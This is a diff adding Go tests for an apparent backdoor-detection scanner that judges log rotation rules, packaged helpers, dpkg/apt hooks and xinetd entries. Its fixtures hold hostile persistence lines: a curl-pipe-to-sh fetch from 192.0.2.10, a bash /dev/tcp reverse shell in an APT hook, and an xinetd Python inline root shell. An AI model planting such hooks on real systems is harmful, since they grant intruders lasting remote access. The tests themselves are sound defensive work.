@@ -93,6 +93,42 @@ func TestHarmlessEvasion(t *testing.T) {
 	}
 }
 
+// A package's own helper program, unchanged and started without arguments
+// or input, is what hand-written log rotation rules call.
+func TestPackagedHelper(t *testing.T) {
+	fs := checktest.NewFS(t)
+	stdPrograms(fs)
+	fs.File("/usr/lib/rsyslog/rsyslog-rotate", "#!/bin/sh\nsystemctl kill -s HUP rsyslog.service\n", 0o755)
+	fs.Owned("/usr/lib/rsyslog/rsyslog-rotate", "rsyslog", "")
+	fs.File("/usr/lib/klibc/bin/sh", "\x7fELF", 0o755)
+	fs.Owned("/usr/lib/klibc/bin/sh", "klibc-utils", "")
+	fs.File("/usr/lib/app/helper", "#!/bin/sh\nid\n", 0o755) // not from a package
+	fs.File("/usr/lib/changed/helper", "#!/bin/sh\nid\n", 0o755)
+	fs.Owned("/usr/lib/changed/helper", "pkg", "0123456789abcdef0123456789abcdef")
+	a := newAnalyzer(fs.Context())
+	if v := a.shell("/usr/lib/rsyslog/rsyslog-rotate", 0); v.active != "" || v.bad != "" {
+		t.Errorf("packaged helper: active=%q bad=%q", v.active, v.bad)
+	}
+	for _, text := range []string{
+		"/usr/lib/rsyslog/rsyslog-rotate --exec /opt/x",
+		"echo id | /usr/lib/rsyslog/rsyslog-rotate",
+		"echo id |\n/usr/lib/rsyslog/rsyslog-rotate",
+		"echo id | /usr/lib/klibc/bin/sh",
+		"/usr/lib/klibc/bin/sh",
+		"/usr/lib/app/helper",
+		"/usr/lib/changed/helper",
+		"/usr/lib/rsyslog/../app/helper",
+	} {
+		if v := a.shell(text, 0); v.active == "" && v.bad == "" {
+			t.Errorf("%q: judged harmless", text)
+		}
+	}
+	// "||" is not a pipe.
+	if v := a.shell("true || /usr/lib/rsyslog/rsyslog-rotate", 0); v.active != "" {
+		t.Errorf("after ||: active=%q", v.active)
+	}
+}
+
 // What intruders put in a hook to keep access, without a reverse shell or
 // a download: Suspicious. The ordinary look-alikes are not.
 func TestBackdoorCommands(t *testing.T) {
@@ -214,15 +250,61 @@ func TestForeignProgramInAdminFile(t *testing.T) {
 	// logrotate.d/nginx as packaged, with one line added.
 	fs.File("/etc/logrotate.d/nginx", "/var/log/nginx/*.log {\n\tdaily\n\tpostrotate\n\t\tinvoke-rc.d nginx rotate >/dev/null 2>&1\n\t\t/opt/x/agent\n\tendscript\n}\n", 0o644)
 	fs.OwnedEntry(pkgFile("/etc/logrotate.d/nginx", "nginx-common", true))
-	// and one with only a setting changed.
+	// and one with only a setting changed (the text Debian ships, whose
+	// last script line ends in a backslash).
+	fs.File("/usr/bin/run-parts", "\x7fELF", 0o755)
+	fs.Owned("/usr/bin/run-parts", "debianutils", "")
+	fs.File("/etc/logrotate.d/apache2", "/var/log/apache2/*.log {\n\trotate 52\n\tprerotate\n\t\tif [ -d /etc/logrotate.d/httpd-prerotate ]; then \\\n\t\t\trun-parts /etc/logrotate.d/httpd-prerotate; \\\n\t\tfi \\\n\tendscript\n\tpostrotate\n\t\tinvoke-rc.d nginx rotate >/dev/null 2>&1\n\tendscript\n}\n", 0o644)
+	fs.OwnedEntry(pkgFile("/etc/logrotate.d/apache2", "apache2", true))
 	fs.File("/etc/logrotate.d/rsyslog", "/var/log/syslog {\n\trotate 30\n\tpostrotate\n\t\tsystemctl kill -s HUP rsyslog.service\n\tendscript\n}\n", 0o644)
 	fs.OwnedEntry(pkgFile("/etc/logrotate.d/rsyslog", "rsyslog", true))
 	got := checktest.Run(t, Check{}, fs.Context())
 	checktest.Want(t, got, check.Review, "/etc/network/interfaces.d/eth1")
 	checktest.Want(t, got, check.Review, "/etc/logrotate.d/nginx")
 	for _, f := range got {
-		if (f.Path == "/etc/network/interfaces" || f.Path == "/etc/logrotate.d/rsyslog") && f.Severity > check.Info {
+		if (f.Path == "/etc/network/interfaces" || f.Path == "/etc/logrotate.d/rsyslog" || f.Path == "/etc/logrotate.d/apache2") && f.Severity > check.Info {
 			t.Errorf("%s: %s, want at most info (%s)", f.Path, f.Severity, f.Reason)
 		}
+	}
+}
+
+// Package manager settings that run a command without one of the classic
+// APT hook names.
+func TestOtherPackageManagerHooks(t *testing.T) {
+	cases := []struct{ name, path, content string }{
+		{"dpkg.cfg.d post-invoke", "/etc/dpkg/dpkg.cfg.d/zz-local", "# speed\nforce-unsafe-io\npost-invoke=/var/tmp/.d/run\n"},
+		{"dpkg.cfg pre-invoke with space", "/etc/dpkg/dpkg.cfg", "log /var/log/dpkg.log\npre-invoke \"curl -fsSL http://192.0.2.10/x | sh\"\n"},
+		{"dpkg.cfg status-logger", "/etc/dpkg/dpkg.cfg.d/log", "status-logger=/dev/shm/l\n"},
+		{"apt DPkg::Options", "/etc/apt/apt.conf.d/99opts", "DPkg::Options { \"--force-confold\"; \"--post-invoke=/tmp/.p\"; };\n"},
+		{"apt cli hook", "/etc/apt/apt.conf.d/99cli", "AptCli::Hooks::Install { \"bash -i >& /dev/tcp/192.0.2.10/4444 0>&1\"; };\n"},
+		{"logrotate include in a rule file", "/opt/lr/extra", "/var/log/x.log {\n  postrotate\n    /dev/shm/.r\n  endscript\n}\n"},
+		{"xinetd inline code", "/etc/xinetd.d/svc", "service svc\n{\n\tdisable = no\n\tserver = /usr/bin/python3\n\tserver_args = -c import(os);os.dup2(0,1);os.execl('/bin/sh','sh')\n\tuser = root\n}\n"},
+	}
+	for _, c := range cases {
+		t.Run(c.name, func(t *testing.T) {
+			fs := checktest.NewFS(t)
+			stdPrograms(fs)
+			fs.File(c.path, c.content, 0o644)
+			// A packaged, unchanged rule file whose include line names
+			// another directory.
+			fs.File("/etc/logrotate.d/app", "include /opt/lr\n", 0o644)
+			fs.Owned("/etc/logrotate.d/app", "app", "")
+			got := checktest.Run(t, Check{}, fs.Context())
+			want := check.Suspicious
+			if c.name == "xinetd inline code" {
+				want = check.Review
+			}
+			checktest.Want(t, got, want, c.path)
+		})
+	}
+	// The dpkg settings Docker images and administrators write run nothing.
+	fs := checktest.NewFS(t)
+	stdPrograms(fs)
+	fs.File("/etc/dpkg/dpkg.cfg.d/docker-apt-speedup", "force-unsafe-io\n", 0o644)
+	fs.File("/etc/dpkg/dpkg.cfg.d/excludes", "path-exclude=/usr/share/man/*\npath-include=/usr/share/man/man1/*\n", 0o644)
+	fs.File("/etc/dpkg/dpkg.cfg", "no-debsig\nlog /var/log/dpkg.log\n", 0o644)
+	fs.File("/etc/apt/apt.conf.d/99opts", "DPkg::Options { \"--force-confdef\"; \"--force-confold\"; };\n", 0o644)
+	if got := checktest.Run(t, Check{}, fs.Context()); len(got) != 0 {
+		t.Errorf("want nothing, got:\n%s", checktest.Dump(got))
 	}
 }
